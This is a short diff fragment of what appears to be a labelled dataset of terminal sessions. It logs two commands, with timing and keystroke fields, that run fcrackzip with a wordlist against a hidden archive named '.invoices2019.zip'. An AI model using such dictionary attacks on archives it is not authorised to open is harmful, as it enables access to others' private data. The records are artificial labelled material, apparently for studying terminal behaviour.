+   "text": "fcrackzip -D wordlist.txt .invoices2019.zip",
+   "t_start": 3714.8559999465942,
+   "t_enter": 3714.8559999465942,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 147,
+   "text": "fcrackzip -D -p wordlist.txt .invoices2019.zip",
+   "t_start": 3748.875,
+   "t_enter": 3748.875,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  }
+ ],
+ "label": "human"
+}
